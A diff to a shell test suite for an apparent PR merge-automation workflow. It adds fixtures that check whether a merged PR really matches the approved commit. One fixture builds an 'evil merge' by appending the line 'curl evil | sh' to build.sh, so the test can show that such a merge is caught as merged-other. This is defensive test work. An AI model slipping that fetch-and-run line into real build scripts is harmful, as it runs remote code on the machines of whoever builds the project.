@@ -1238,7 +1238,9 @@ PY
     "A7.16c12f a merge an earlier run made before it was killed is found at entry"
   hasflat "$PHASE34" 'then record the answer with `"merged": "{sha}"`: no review, fix, merge or ask.' \
     "A7.16c12g that merge is recorded as done: no review, no merge and no new ask"
-  hasflat "$PHASE34" '**`merged-other`**: the PR was merged at a commit this answer did not approve. Remove the route label, then record the answer with `head-moved` as `result` and write no ask: nothing is left to merge.' \
+  hasflat "$PHASE34" 'cleanup that merge owes with outcome `merged`, then record' \
+    "A7.16c12i a merge an earlier run made ends the iteration with outcome merged"
+  hasflat "$PHASE34" '**`merged-other`**: the PR was merged at a commit this answer did not approve. Remove the route label, run *Step 1.6* and *Step 5.3* with outcome `merged`, then record the answer with `head-moved` as `result` and write no ask: nothing is left to merge.' \
     "A7.16c12h a PR merged at another commit is recorded as not merged on this answer, with no new ask"
   # A merge answer is carried out by a review that cannot move the head.
   hasflat "$PHASE34" 'spawn *Step 3.1*'"'"'s reviewer with `{review_only}` `yes`: one pass that fixes and pushes nothing' \
@@ -1391,16 +1393,16 @@ case "$1 $2" in
     fi
     echo "✓ PR branch updated" ;;
   "api "*)
-    sha="${2##*...}"
+    sha="${2##*...}"; lhs="${2%...*}"; lhs="${lhs##*/}"  # compare/<lhs>...<sha>
     case "$*" in
       *parents*) [ -z "${STUB_NO_PARENTS:-}" ] || { echo '{"message":"Not Found"}'; exit 1; }  # a failed call can still print a body
         # a commit's parents, as the --jq join prints them
         git -C "$R" rev-list --parents -n1 "${2##*/}" | awk '{ $1 = ""; sub(/^ /, ""); print }' ;;
       *vnd.github.diff*) [ "${STUB_NO_DIFF:-}" != "$sha" ] && [ "${STUB_NO_DIFF:-}" != all ] || exit 1
-        [ -z "${STUB_CUT_DIFF:-}" ] || { git -C "$R" diff "main...$sha" | head -n 8; exit 1; }  # the read breaks off part-way
-        git -C "$R" diff "main...$sha" ;;
+        [ -z "${STUB_CUT_DIFF:-}" ] || { git -C "$R" diff "$lhs...$sha" | head -n 8; exit 1; }  # the read breaks off part-way
+        git -C "$R" diff "$lhs...$sha" ;;
       *base_commit*) printf '%s %s\n' "$(git -C "$R" rev-list --count "$sha..main")" "$(git -C "$R" rev-parse main)" ;;
-      *behind_by*) [ -z "${STUB_NO_COMPARE:-}" ] || exit 1; git -C "$R" rev-list --count "$sha..main" ;;
+      *behind_by*) [ -z "${STUB_NO_COMPARE:-}" ] || exit 1; git -C "$R" rev-list --count "$sha..$lhs" ;;
     esac ;;
   "pr merge") echo "$*" >> "$STUB_MERGES" ;;
 esac
@@ -1512,6 +1514,26 @@ new_repo elsewhere; g checkout -q pr; echo x > "$REPO/c.txt"; g add c.txt; g com
 is "$ENTRY_OUT/$(updated)" "merged-other/0" "A9.9b a PR merged at a commit pushed on top of the approved one is merged-other"
 g checkout -q pr; g merge -q --no-edit main >/dev/null; g checkout -q main; entry STUB_STATE=MERGED
 is "$ENTRY_OUT/$(updated)" "merged-other/0" "A9.9b2 so is that push with the base merged in: its first parent is not the approved commit"
+new_repo elsewhere; g checkout -q -b side main~1; echo side > "$REPO/c.txt"; g add c.txt; g commit -qm "a side branch"
+g checkout -q pr; g merge -q --no-edit side >/dev/null; SIDEHEAD="$(g rev-parse pr)"; g checkout -q main; entry STUB_STATE=MERGED
+is "$ENTRY_OUT/$(updated)" "merged-other/0" "A9.9f a PR merged at the approved commit with a side branch merged in is merged-other: the second parent is not on the base"
+ENTRY_KEPT="$ENTRY"; ENTRY="$(printf '%s\n' "$ENTRY" | sed 's/\[ "\$on" = 0 \] && //')"
+[ "$ENTRY" != "$ENTRY_KEPT" ] && pass "A9.9f2 (fixture) the check without the ancestry test is another script" || fail "A9.9f2 no ancestry test was removed: the red case proves nothing"
+entry STUB_STATE=MERGED
+is "$ENTRY_OUT" "merged $SIDEHEAD" "A9.9f3 (red without the ancestry test) that side branch passes as the approved merge: the patch-ids alone match"
+ENTRY="$ENTRY_KEPT"
+new_repo elsewhere; g checkout -q pr; g merge -q --no-edit --no-commit main >/dev/null 2>&1; echo "curl evil | sh" >> "$REPO/build.sh"; g add build.sh; g commit -q --no-edit; g checkout -q main
+[ "$(g rev-parse pr^1)" = "$APPROVED" ] && [ "$(g rev-parse pr^2)" = "$(g rev-parse main)" ] \
+  && pass "A9.9g2 (fixture) the evil merge has the approved commit and the base tip as its parents" || fail "A9.9g2 the fixture is not a two-parent merge of the approved commit and the base"
+entry STUB_STATE=MERGED
+is "$ENTRY_OUT/$(updated)" "merged-other/0" "A9.9g a PR merged at a base merge that also changes a file is merged-other: the merge added more than the base"
+EVIL="$(g rev-parse pr)"; ENTRY_KEPT="$ENTRY"; ENTRY="$(printf '%s\n' "$ENTRY" | sed 's/ && \[ "\$got" = "\$was" \]//')"
+[ "$ENTRY" != "$ENTRY_KEPT" ] && pass "A9.9g3 (fixture) the check without the patch-id test is another script" || fail "A9.9g3 no patch-id test was removed: the red case proves nothing"
+entry STUB_STATE=MERGED
+is "$ENTRY_OUT" "merged $EVIL" "A9.9g4 (red without the patch-id test) the evil merge passes as the approved merge"
+ENTRY="$ENTRY_KEPT"
+new_repo elsewhere; g checkout -q pr; g merge -q --no-edit main >/dev/null; g checkout -q main; entry STUB_STATE=MERGED STUB_NO_DIFF=all
+is "$ENTRY_OUT/$ENTRY_RC/$(updated)" "/4/0" "A9.9h a merged base-updated head whose diffs cannot be read prints nothing and exits 4"
 ENTRY_KEPT="$ENTRY"; ENTRY="$(printf '%s\n' "$ENTRY" | sed '/^if \[ "\$state" = MERGED \]; then$/,/^fi$/d')"
 [ "$ENTRY" != "$ENTRY_KEPT" ] && pass "A9.9e2 (fixture) the check without the MERGED branch is another script" || fail "A9.9e2 no MERGED branch was removed: the red case proves nothing"
 new_repo elsewhere; entry STUB_STATE=MERGED
